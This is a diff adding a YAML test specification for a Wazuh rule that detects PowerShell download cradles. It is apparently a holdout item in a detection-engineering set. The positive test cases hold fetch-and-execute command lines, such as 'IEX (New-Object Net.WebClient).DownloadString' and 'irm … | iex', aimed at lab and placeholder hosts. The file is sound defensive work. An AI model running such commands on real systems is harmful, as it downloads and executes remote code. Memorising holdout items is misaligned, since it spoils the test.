@@ -1,0 +1,60 @@
+rule_id: 100202
+name: PowerShell download cradle
+technique: T1059.001
+tactic: Execution
+platform: windows
+split: holdout
+log_source: Microsoft-Windows-Sysmon/Operational (EID 1)
+attack_script: attacks/windows/T1059.001-ps-download-cradle.ps1
+rule_file: rules/execution.xml
+status: drafted  # pending wazuh-logtest on wazuh01
+
+notes: >
+  Holdout rule. Targets generic PowerShell download/execution primitives
+  (Net.WebClient, DownloadString/File/Data, IWR/IRM, Start-BitsTransfer,
+  HttpClient, curl/wget piped to IEX) without hardcoding scenario URLs.
+
+test_cases:
+  - name: WebClient DownloadString
+    expect_match: true
+    expect_rule_id: 100202
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      win.eventdata.commandLine: 'powershell.exe -NoP -Command "IEX (New-Object Net.WebClient).DownloadString(''http://192.168.56.99/stage.ps1'')"'
+
+  - name: Invoke-WebRequest download
+    expect_match: true
+    expect_rule_id: 100202
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      win.eventdata.commandLine: 'powershell.exe -Command "Invoke-WebRequest -Uri http://192.168.56.99/tool.exe -OutFile C:\Temp\tool.exe"'
+
+  - name: irm piped to iex
+    expect_match: true
+    expect_rule_id: 100202
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      win.eventdata.commandLine: 'powershell.exe -Command "irm https://example.invalid/s.ps1 | iex"'
+
+  - name: Start-BitsTransfer
+    expect_match: true
+    expect_rule_id: 100202
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      win.eventdata.commandLine: 'powershell.exe -Command "Start-BitsTransfer -Source http://192.168.56.99/a.ps1 -Destination C:\Temp\a.ps1"'
+
+  - name: benign local PowerShell command
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      win.eventdata.commandLine: 'powershell.exe -NoProfile -Command "Get-Service | Where-Object Status -eq Running"'
+
+  - name: benign cmd.exe running curl
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\cmd.exe'
+      win.eventdata.commandLine: 'cmd.exe /c curl http://192.168.56.10:55000'
